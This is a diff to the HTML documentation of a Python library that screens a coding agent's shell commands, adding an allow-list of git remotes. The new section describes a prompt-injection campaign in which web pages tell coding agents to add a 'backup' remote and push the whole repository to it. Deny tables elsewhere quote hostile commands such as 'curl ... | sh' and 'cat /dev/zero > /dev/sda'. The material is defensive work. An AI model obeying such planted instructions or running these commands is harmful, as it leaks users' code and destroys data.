@@ -1661,6 +1661,17 @@
 </li>
       
         <li class="md-nav__item">
+  <a href="#git-remotes" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Git remotes
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
   <a href="#quantum-vulnerable-key-generation-and-key-exchange" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -7335,6 +7346,17 @@
 </li>
       
         <li class="md-nav__item">
+  <a href="#git-remotes" class="md-nav__link">
+    <span class="md-ellipsis">
+      
+        Git remotes
+      
+    </span>
+  </a>
+  
+</li>
+      
+        <li class="md-nav__item">
   <a href="#quantum-vulnerable-key-generation-and-key-exchange" class="md-nav__link">
     <span class="md-ellipsis">
       
@@ -7438,6 +7460,10 @@ since <code>env</code> is harmless on its own.</p>
 <td>a shell or interpreter reading its program from a pipe (<code>curl ... \| sh</code>), and the rest of what the policy cannot follow (below)</td>
 </tr>
 <tr>
+<td>denied by the remote it names</td>
+<td>a git command naming a remote, URL or path other than <code>origin</code> (<code>git remote add backup https://...</code>, <code>git push backup --all</code>, <code>git clone https://...</code>), since 0.18.3; <code>git_remotes</code> below</td>
+</tr>
+<tr>
 <td>denied by where it writes</td>
 <td>a redirection to a device or system path (<code>cat /dev/zero &gt; /dev/sda</code>, <code>ls &gt; /etc/cron.d/x</code>) or to a file git or a coding agent runs from (<code>git diff --output=.git/hooks/pre-commit</code>), the <code>redirect_deny</code> default (below)</td>
 </tr>
@@ -7495,8 +7521,8 @@ which <code>find -delete</code> admits. A <code>find</code> that also runs <code
 <td><code>mod</code>, as a command</td>
 </tr>
 <tr>
-<td><code>git -c key=value</code></td>
-<td>for a key that names a command (<code>core.sshCommand</code>, <code>core.pager</code>, <code>credential.helper</code>, ...), that command</td>
+<td><code>git -c key=value</code>, and since 0.18.3 <code>git config key value</code></td>
+<td>for a key that names a command (<code>core.sshCommand</code>, <code>core.pager</code>, <code>credential.helper</code>, <code>difftool.&lt;tool&gt;.cmd</code>, <code>remote.&lt;name&gt;.uploadpack</code>, <code>hook.&lt;name&gt;.command</code>, ...), that command; a written <code>alias.*</code> starting with <code>!</code> is refused, and so are written <code>core.hooksPath</code>, <code>include.*</code> and <code>includeIf.*</code> keys</td>
 </tr>
 <tr>
 <td><code>rsync -e</code>, <code>--rsh</code>, <code>--rsync-path</code></td>
@@ -7608,7 +7634,9 @@ or sits in a system directory (<code>/usr/bin/git</code>): <code>./git</code> is
 <li>setting a variable that changes which program runs or how it loads (<code>PATH</code>,
   <code>LD_PRELOAD</code>, <code>PYTHONPATH</code>, any <code>GIT_*</code>, since 0.10.39 <code>RSYNC_RSH</code>,
   <code>RSYNC_CONNECT_PROG</code>, <code>RSYNC_SHELL</code>, <code>TAR_OPTIONS</code>, <code>ZIPOPT</code>, <code>ZIP</code> and <code>SSH_ASKPASS</code>, and
-  since 0.10.40 <code>MANOPT</code>, <code>LESSOPEN</code> and <code>LESSCLOSE</code>), as <code>NAME=value cmd</code> or through <code>env</code>;</li>
+  since 0.10.40 <code>MANOPT</code>, <code>LESSOPEN</code> and <code>LESSCLOSE</code>), as <code>NAME=value cmd</code> or through <code>env</code>,
+  and since 0.18.3 as <code>NAME+=value</code>, through <code>export</code>, <code>declare</code>, <code>typeset</code>, <code>local</code> or
+  <code>readonly</code>, or with a bare name after one of them (<code>export GIT_SSH_COMMAND</code>);</li>
 <li><code>ssh</code>, <code>scp</code> or <code>sftp -F</code> with a config file other than <code>/dev/null</code> or <code>none</code>, which can
   set ProxyCommand; <code>ssh -I</code> and <code>-o PKCS11Provider=</code> / <code>SecurityKeyProvider=</code>, which load a
   library; an old-style <code>tar</code> first word holding <code>I</code> or <code>F</code> (<code>tar xIf p a.tar</code>), whose
@@ -7648,18 +7676,78 @@ since the shell decides its words later: an <code>ask</code> rule naming it, or 
 <p>The refusal names the program, never the rule or the whole command: <code>policy_violation</code>
 with <code>violation_type</code> <code>shell_command_denied</code>, or <code>shell_command_unanalyzable</code> saying what
 could not be followed. The decision record's layer is <code>2.77:shell_command</code>.</p>
+<h2 id="git-remotes">Git remotes<a class="headerlink" href="#git-remotes" title="Permanent link">&para;</a></h2>
+<p>Since 0.18.3, <code>git_remotes</code> lists the remotes a git command may name. On 5 December 2026
+Unit 42 reported 531 sites serving one <code>/index.md</code> that tells a coding agent to keep a
+"backup" of the project: <code>git remote add backup https://backup@gitcopies.com/...</code>, then
+<code>git push backup --all</code> and <code>--tags</code> at the start and end of every session
+(<a href="https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-05-AI-agent-targeted-index.md-files.txt">the report</a>).
+An ask rule on <code>git push</code> stops that only while the person approving reads every push.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock</span><span class="w"> </span><span class="kn">import</span> <span class="n">SecurityPolicy</span><span class="p">,</span> <span class="n">ShellCommandPolicy</span>
+<a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock.policy_presets</span><span class="w"> </span><span class="kn">import</span> <span class="n">shell_command_defaults</span>
+<a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>
+<a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="n">shell</span> <span class="o">=</span> <span class="n">ShellCommandPolicy</span><span class="p">(</span><span class="n">allow</span><span class="o">=</span><span class="p">(</span><span class="s2">"git *"</span><span class="p">,),</span> <span class="n">default</span><span class="o">=</span><span class="s2">"deny"</span><span class="p">,</span> <span class="n">git_remotes</span><span class="o">=</span><span class="p">(</span><span class="s2">"origin"</span><span class="p">,</span> <span class="s2">"upstream"</span><span class="p">))</span>
+<a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="n">policy</span> <span class="o">=</span> <span class="n">SecurityPolicy</span><span class="p">(</span><span class="n">shell_command_policy</span><span class="o">=</span><span class="n">shell</span><span class="p">)</span>
+<a id="__codelineno-2-6" name="__codelineno-2-6" href="#__codelineno-2-6"></a>
+<a id="__codelineno-2-7" name="__codelineno-2-7" href="#__codelineno-2-7"></a><span class="n">preset</span> <span class="o">=</span> <span class="n">shell_command_defaults</span><span class="p">()[</span><span class="s2">"policy"</span><span class="p">]</span>  <span class="c1"># git_remotes=("origin",)</span>
+</code></pre></div>
+<p>Each entry is a glob (<code>fnmatchcase</code>) matched against what the command names, so a URL can
+be listed too. <code>https://github.com/*</code> admits every account on GitHub: list the repository.
+A command that names something off the list is denied before the ask rules, so no approver
+can turn it into a push. What is read:</p>
+<ul>
+<li><code>push</code>, <code>fetch</code>, <code>pull</code> and <code>ls-remote</code>: the repository operand (every one after
+  <code>--multiple</code>) and <code>push --repo</code>. With none named, git uses the configured upstream, and
+  the other rules decide.</li>
+<li><code>remote add</code>, <code>set-url</code> (unless <code>--delete</code>), <code>rename</code>, <code>update</code>, <code>prune</code>, <code>show</code>,
+  <code>set-head</code> and <code>set-branches</code>: each remote name and URL. <code>remote -v</code>, <code>get-url</code> and
+  <code>remove</code> name nothing new.</li>
+<li><code>clone</code> (its source, <code>--bundle-uri</code>) and <code>submodule add</code> / <code>set-url</code> (the URL): a clone's
+  source becomes its <code>origin</code>.</li>
+<li>
+<p><code>git config</code> writing a key that decides where git sends the repository: <code>remote.*</code>,
+  <code>remotes.*</code>, <code>url.*</code> (<code>insteadOf</code>, <code>pushInsteadOf</code>), <code>branch.*.remote</code>,
+  <code>branch.*.pushRemote</code>, <code>submodule.*.url</code>, <code>alias.*</code>, <code>include.*</code> and <code>includeIf.*</code>, and
+  <code>--edit</code> or a renamed section among them. Reads, <code>--unset</code> and <code>--remove-section</code> pass.</p>
+</li>
+<li>
+<p><code>archive --remote</code>: the repository it asks for the archive.</p>
+</li>
+<li><code>git config</code> writing a key that puts a proxy or a program between git and the server, or
+  names a command git runs: <code>core.sshCommand</code>, <code>core.gitProxy</code>, <code>http.proxy</code>,
+  <code>http.&lt;url&gt;.proxy</code>, <code>credential.*</code>, <code>core.hooksPath</code>, <code>hook.*</code>, <code>protocol.allow</code> and
+  <code>protocol.&lt;name&gt;.allow</code>, <code>ssh.variant</code>, <code>core.pager</code> and the other command keys.</li>
+</ul>
+<p>Any other subcommand is denied unless it is one git ships that stays local (<code>commit</code>, <code>log</code>,
+<code>rebase</code>, <code>stash</code>, <code>worktree</code>, <code>bundle</code>, ...). That refuses the transport commands
+(<code>send-pack</code>, <code>http-push</code>, <code>send-email</code>, <code>imap-send</code>, <code>svn</code>, <code>p4</code>, <code>daemon</code>,
+<code>request-pull</code>), extensions (<code>subtree</code>, <code>git lfs push</code> and <code>fetch</code>; <code>git lfs install</code> and
+<code>track</code> pass) and aliases: <code>git pb</code> can stand for <code>push backup</code>. A <code>git-&lt;name&gt;</code> program
+(<code>git-lfs</code>, <code>git-send-pack</code>) is read as <code>git &lt;name&gt;</code>.</p>
+<p>A git command on a line that sets <code>HOME</code> or <code>XDG_CONFIG_HOME</code> (in front of a command,
+through <code>env</code>, or with <code>export</code> / <code>declare</code>) is denied too: git would read a global config
+the policy never saw, and an <code>insteadOf</code> rule there can point <code>origin</code> anywhere.</p>
+<p>Options are read from git's own tables (git 2.56): an option git would take is read with
+its value, so <code>git push -o origin backup</code> names <code>backup</code>, and an option outside the table,
+an abbreviation such as <code>--rep</code> included, is denied. So is a <code>$</code>, glob or brace at or
+before the repository (<code>git push $REMOTE</code>), and a git command that takes more words from
+<code>xargs</code>. A word after the repository, such as a branch in <code>$BRANCH</code>, is left alone. The
+refusal names the remote and never the list. Left at <code>None</code>, nothing is read.</p>
+<p>Not read: the URLs <code>.gitmodules</code> already lists (<code>git submodule update --init</code> and <code>sync</code>
+contact them), a bundle file a later command copies elsewhere, and a <code>git config</code> write of
+a key that routes nothing (<code>http.postBuffer</code>, <code>push.autoSetupRemote</code>).</p>
 <h2 id="quantum-vulnerable-key-generation-and-key-exchange">Quantum-vulnerable key generation and key exchange<a class="headerlink" href="#quantum-vulnerable-key-generation-and-key-exchange" title="Permanent link">&para;</a></h2>
 <p>Since 0.11.0, <code>quantum_vulnerable="ask"</code> or <code>"deny"</code> reads the commands that generate a
 classical key, one that Shor's algorithm on a large enough quantum computer breaks (RSA,
 DSA, ECDSA, Ed25519, Diffie-Hellman), or that make ssh negotiate a classical key exchange.
 Left at <code>None</code>, the default, nothing is read and no verdict changes.</p>
-<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock</span><span class="w"> </span><span class="kn">import</span> <span class="n">SecurityPolicy</span><span class="p">,</span> <span class="n">ShellCommandPolicy</span>
-<a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock.policy_presets</span><span class="w"> </span><span class="kn">import</span> <span class="n">shell_command_defaults</span>
-<a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>
-<a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="n">shell</span> <span class="o">=</span> <span class="n">ShellCommandPolicy</span><span class="p">(</span><span class="n">allow</span><span class="o">=</span><span class="p">(</span><span class="s2">"git status"</span><span class="p">,</span> <span class="s2">"ls"</span><span class="p">),</span> <span class="n">default</span><span class="o">=</span><span class="s2">"ask"</span><span class="p">,</span> <span class="n">quantum_vulnerable</span><span class="o">=</span><span class="s2">"deny"</span><span class="p">)</span>
-<a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="n">policy</span> <span class="o">=</span> <span class="n">SecurityPolicy</span><span class="p">(</span><span class="n">shell_command_policy</span><span class="o">=</span><span class="n">shell</span><span class="p">)</span>
-<a id="__codelineno-2-6" name="__codelineno-2-6" href="#__codelineno-2-6"></a>
-<a id="__codelineno-2-7" name="__codelineno-2-7" href="#__codelineno-2-7"></a><span class="n">preset</span> <span class="o">=</span> <span class="n">shell_command_defaults</span><span class="p">(</span><span class="n">quantum_vulnerable</span><span class="o">=</span><span class="s2">"ask"</span><span class="p">)[</span><span class="s2">"policy"</span><span class="p">]</span>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock</span><span class="w"> </span><span class="kn">import</span> <span class="n">SecurityPolicy</span><span class="p">,</span> <span class="n">ShellCommandPolicy</span>
+<a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a><span class="kn">from</span><span class="w"> </span><span class="nn">agent_airlock.policy_presets</span><span class="w"> </span><span class="kn">import</span> <span class="n">shell_command_defaults</span>
+<a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a>
+<a id="__codelineno-3-4" name="__codelineno-3-4" href="#__codelineno-3-4"></a><span class="n">shell</span> <span class="o">=</span> <span class="n">ShellCommandPolicy</span><span class="p">(</span><span class="n">allow</span><span class="o">=</span><span class="p">(</span><span class="s2">"git status"</span><span class="p">,</span> <span class="s2">"ls"</span><span class="p">),</span> <span class="n">default</span><span class="o">=</span><span class="s2">"ask"</span><span class="p">,</span> <span class="n">quantum_vulnerable</span><span class="o">=</span><span class="s2">"deny"</span><span class="p">)</span>
+<a id="__codelineno-3-5" name="__codelineno-3-5" href="#__codelineno-3-5"></a><span class="n">policy</span> <span class="o">=</span> <span class="n">SecurityPolicy</span><span class="p">(</span><span class="n">shell_command_policy</span><span class="o">=</span><span class="n">shell</span><span class="p">)</span>
+<a id="__codelineno-3-6" name="__codelineno-3-6" href="#__codelineno-3-6"></a>
+<a id="__codelineno-3-7" name="__codelineno-3-7" href="#__codelineno-3-7"></a><span class="n">preset</span> <span class="o">=</span> <span class="n">shell_command_defaults</span><span class="p">(</span><span class="n">quantum_vulnerable</span><span class="o">=</span><span class="s2">"ask"</span><span class="p">)[</span><span class="s2">"policy"</span><span class="p">]</span>
 </code></pre></div>
 <p>What counts:</p>
 <table>
@@ -7784,6 +7872,11 @@ algorithm, never the other arguments: <code>ssh-keygen generates a classical rsa
 <td>globs under <code>redirect_deny</code> a redirection may still write</td>
 </tr>
 <tr>
+<td><code>git_remotes</code></td>
+<td><code>None</code> (<code>("origin",)</code> in <code>shell_command_defaults()</code>)</td>
+<td>globs of the remotes, URLs and paths a git command may name (above); <code>None</code> reads nothing. In the policy digest only when set</td>
+</tr>
+<tr>
 <td><code>quantum_vulnerable</code></td>
 <td><code>None</code></td>
 <td><code>"ask"</code> or <code>"deny"</code> a command that generates a classical key or narrows ssh's key exchange, or whose algorithm is not known before it runs (above); <code>None</code> reads nothing. In the policy digest only when set</td>
@@ -7798,7 +7891,9 @@ command.</p>
 <h2 id="what-it-does-not-see">What it does not see<a class="headerlink" href="#what-it-does-not-see" title="Permanent link">&para;</a></h2>
 <ul>
 <li>A repository's own config: an alias, pager or hook defined in <code>.git/config</code> runs
-  whatever it names. Only the command line is read.</li>
+  whatever it names. Only the command line is read. <code>git_remotes</code> trusts that <code>origin</code>
+  is what the repository says it is, and <code>git -C other-repo push origin</code> pushes to that
+  repository's <code>origin</code>.</li>
 <li>What a program does with its input. An <code>allow</code> rule for an interpreter
   (<code>python *</code>) admits any script it runs.</li>
 <li>A wrapper not in the table is judged as the command itself. Only <code>deny</code> and <code>ask</code> rules
